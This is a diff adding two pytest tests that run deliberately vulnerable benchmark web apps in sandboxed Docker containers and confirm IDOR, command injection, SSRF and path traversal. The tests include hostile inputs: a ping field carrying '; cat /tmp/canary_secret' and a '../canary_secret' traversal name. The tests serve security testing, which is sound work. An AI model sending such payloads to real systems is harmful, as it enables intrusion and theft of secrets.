@@ -235,3 +235,126 @@ async def test_live_docker_e2e_fastapi_path_traversal_and_ssti() -> None:
         assert ssti_oracle["confirmed"] is True
     finally:
         await sandbox_svc.stop_app()
+
+
+@pytest.mark.docker
+@pytest.mark.skipif(not _docker_available(), reason="Docker daemon not reachable")
+async def test_live_docker_e2e_go_gin_idor_and_cmd_injection() -> None:
+    """Build and run go_gin_ops in a real hardened Docker container and confirm IDOR + RCE."""
+    target_dir = Path("benchmarks/targets/go_gin_ops")
+    runner = DockerSandboxRunner(
+        SandboxConfig(
+            startup_timeout_s=60.0,
+            disable_outbound=True,
+            allow_host_oob=True,
+            read_only_root=True,
+            drop_all_caps=True,
+        )
+    )
+    sandbox_svc = SandboxToolService(
+        runner=runner,
+        identities={
+            "attacker": {"X-Auth-Token": "token-alice"},
+            "victim": {"X-Auth-Token": "token-bob"},
+        },
+    )
+    try:
+        start_info = await sandbox_svc.start_app(str(target_dir))
+        assert start_info["status"] == "running"
+
+        # 1. Identity-bound IDOR against Go/Gin container
+        sandbox_svc.set_oracle_context(
+            {
+                "victim_canary": "CANARY_BOB_GO_TICKET_202",
+                "attacker_canary": "ALICE_TICKET_201",
+            }
+        )
+        base_resp = await sandbox_svc.http_probe(
+            "GET", "/api/v1/tickets/201", session_name="attacker"
+        )
+        idor_resp = await sandbox_svc.http_probe(
+            "GET", "/api/v1/tickets/202", session_name="attacker"
+        )
+        assert idor_resp["status_code"] == 200
+        idor_oracle = sandbox_svc.check_oracle(
+            vuln_type="idor",
+            probe_id=idor_resp["probe_id"],
+            baseline_probe_id=base_resp["probe_id"],
+        )
+        assert idor_oracle["confirmed"] is True
+        assert idor_oracle["details"]["identity_bound"] is True
+
+        # 2. Command Injection reading container's dynamically seeded /tmp/canary_secret
+        cmd_resp = await sandbox_svc.http_probe(
+            "POST",
+            "/api/v1/diag/ping",
+            session_name="attacker",
+            json_body={"host": "127.0.0.1; cat /tmp/canary_secret"},
+        )
+        assert cmd_resp["status_code"] == 200
+        cmd_oracle = sandbox_svc.check_oracle(
+            vuln_type="cmd_injection",
+            probe_id=cmd_resp["probe_id"],
+        )
+        assert cmd_oracle["confirmed"] is True
+    finally:
+        await sandbox_svc.stop_app()
+
+
+@pytest.mark.docker
+@pytest.mark.skipif(not _docker_available(), reason="Docker daemon not reachable")
+async def test_live_docker_e2e_express_ssrf_and_path_traversal() -> None:
+    """Build and run express_webhooks in a real Docker container and confirm SSRF + Traversal."""
+    target_dir = Path("benchmarks/targets/express_webhooks")
+    runner = DockerSandboxRunner(
+        SandboxConfig(
+            startup_timeout_s=60.0,
+            disable_outbound=True,
+            allow_host_oob=True,
+            read_only_root=True,
+            drop_all_caps=True,
+        )
+    )
+    sandbox_svc = SandboxToolService(
+        runner=runner,
+        identities={
+            "attacker": {"X-Auth-Token": "token-alice"},
+            "victim": {"X-Auth-Token": "token-bob"},
+        },
+    )
+    try:
+        start_info = await sandbox_svc.start_app(str(target_dir))
+        assert start_info["status"] == "running"
+
+        # 1. Real SSRF from Node/Express container to host bridge LocalOOBListener
+        oob_info = await sandbox_svc.start_oob_listener()
+        token = "express-ssrf-check-882"
+        oob_url = f"{oob_info['base_url']}/cb/{token}"
+        ssrf_resp = await sandbox_svc.http_probe(
+            "POST",
+            "/api/webhooks/test",
+            session_name="attacker",
+            json_body={"url": oob_url},
+        )
+        ssrf_oracle = sandbox_svc.check_oracle(
+            vuln_type="ssrf",
+            probe_id=ssrf_resp["probe_id"],
+            expected_token=token,
+        )
+        assert ssrf_oracle["confirmed"] is True
+
+        # 2. Real Path Traversal reading container's dynamically seeded /tmp/canary_secret
+        pt_resp = await sandbox_svc.http_probe(
+            "GET",
+            "/api/webhooks/template",
+            session_name="attacker",
+            params={"name": "../canary_secret"},
+        )
+        assert pt_resp["status_code"] == 200
+        pt_oracle = sandbox_svc.check_oracle(
+            vuln_type="path_traversal",
+            probe_id=pt_resp["probe_id"],
+        )
+        assert pt_oracle["confirmed"] is True
+    finally:
+        await sandbox_svc.stop_app()
